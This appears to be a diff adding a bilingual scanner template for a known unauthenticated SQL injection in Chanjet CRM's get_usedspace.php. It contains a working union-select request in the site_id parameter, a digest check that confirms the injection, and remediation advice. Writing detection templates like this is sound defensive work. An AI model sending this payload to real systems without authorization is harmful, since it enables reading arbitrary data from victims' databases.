@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-ys-chanjet-usedspace-sqli
+CVEId: "CNVD-2021-12845"
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /webservice/get_usedspace.php?site_id=-1%20and%201=2%20union%20all%20select%20(md5(73819263))
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 'site_id 注入 union select md5 探测值，回显验证注入'
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: f0ba26f824a763b297557a3123f66bcb
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 90
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+Fingerprint: ''
+Lang: [php]
+Tags: [sqli]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 畅捷通 CRM get_usedspace.php SQL 注入（union 回显）
+    Description: |
+      畅捷通 CRM /webservice/get_usedspace.php 的 site_id 参数未过滤即拼入 SQL，无需登录即可 union 注入回显任意查询结果（CNVD-2021-12845）。
+      判定依据：注入 md5(73819263)，响应体出现固定摘要 f0ba26f824a763b297557a3123f66bcb 即证明注入生效。
+      已知边界：面向存在 get_usedspace.php 接口的版本；接口被删除或 WAF 拦截 union 语句时漏报。
+    Solution: |
+      升级官方补丁；对 site_id 做整数化校验并参数化查询。
+    AffectedProducts: 畅捷通 CRM（Chanjet CRM）
+  en:
+    Name: Chanjet CRM get_usedspace.php SQL Injection (union echo)
+    Description: |
+      The site_id parameter of /webservice/get_usedspace.php in Chanjet CRM is concatenated unfiltered; unauthenticated union injection echoes arbitrary results (CNVD-2021-12845).
+      Detection: injecting md5(73819263) must echo the fixed digest f0ba26f824a763b297557a3123f66bcb.
+      Limits: versions exposing get_usedspace.php; missed when the endpoint is removed or union is blocked.
+    Solution: |
+      Apply vendor patch; validate site_id as integer; parameterize queries.
+    AffectedProducts: Chanjet CRM
